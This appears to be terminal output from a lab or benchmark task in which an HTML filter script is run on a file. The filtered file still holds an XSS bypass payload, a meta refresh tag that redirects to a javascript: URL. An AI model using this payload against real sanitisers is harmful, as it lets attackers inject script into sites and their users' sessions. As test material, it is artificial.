@@ -1,0 +1,18 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cp /app/out.html /app/test_copy.html
+root@bd9f6b5d4ed8:/app# python /app/filter.py /app/test_copy.html
+cat /app/test_copy.html
+root@bd9f6b5d4ed8:/app# cat /app/test_copy.html
+<!DOCTYPE html>
+
+<html>
+<head>
+<title>XSS Bypass Test</title>
+<meta content="0;url=javascript:alert('XSS Bypass Successful!')" http-equiv="refresh"/>
+</head>
+<body>
+<h1>Testing XSS Bypass</h1>
+</body>
+</html>
+root@bd9f6b5d4ed8:/app#
